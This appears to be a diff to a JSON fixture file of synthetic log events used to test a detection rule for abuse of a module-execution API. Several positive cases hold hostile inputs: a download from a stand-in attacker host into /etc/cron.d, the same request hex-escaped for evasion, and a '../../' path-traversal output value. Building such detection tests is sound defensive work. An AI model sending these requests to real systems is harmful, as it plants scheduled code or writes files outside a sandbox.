@@ -1,4 +1,47 @@
 [
-  {"expect_match": true, "event": {"Message": "module=image.download params={\"output_dir\":\"/etc/cron.d\",\"url\":\"http://attacker.example/payload\"}"}},
-  {"expect_match": false, "event": {"Message": "module=image.download params={\"output_dir\":\"/sandbox/tmp\",\"url\":\"http://cdn.example/logo.png\"}"}}
+  {
+    "expect_match": true,
+    "origin": "synthetic",
+    "event": {
+      "cs-method": "POST",
+      "cs-uri-stem": "/v1/execute",
+      "cs-body": "{\"module_id\": \"image.download\", \"params\": {\"url\": \"http://files.example/a\", \"output_dir\": \"/etc/cron.d\"}}"
+    }
+  },
+  {
+    "expect_match": true,
+    "origin": "synthetic",
+    "event": {
+      "cs-method": "POST",
+      "cs-uri-stem": "/v1/execute",
+      "cs-body": "{\\x22module_id\\x22: \\x22image.download\\x22, \\x22params\\x22: {\\x22url\\x22: \\x22http://files.example/a\\x22, \\x22output_dir\\x22: \\x22/etc/cron.d\\x22}}"
+    }
+  },
+  {
+    "expect_match": true,
+    "origin": "synthetic",
+    "event": {
+      "cs-method": "POST",
+      "cs-uri-stem": "/v1/workflow/run",
+      "cs-body": "{\"module_id\": \"pdf.fill_form\", \"params\": {\"output\": \"../../outside.pdf\"}}"
+    }
+  },
+  {
+    "expect_match": false,
+    "origin": "synthetic",
+    "event": {
+      "cs-method": "POST",
+      "cs-uri-stem": "/v1/execute",
+      "cs-body": "{\"module_id\": \"image.download\", \"params\": {\"url\": \"http://cdn.example/logo.png\", \"output_dir\": \"/sandbox/tmp\"}}"
+    }
+  },
+  {
+    "expect_match": false,
+    "origin": "synthetic",
+    "event": {
+      "cs-method": "POST",
+      "cs-uri-stem": "/v1/execute",
+      "cs-body": "{\"module_id\": \"text.write\", \"params\": {\"output_path\": \"/etc/app.conf\"}}"
+    }
+  }
 ]
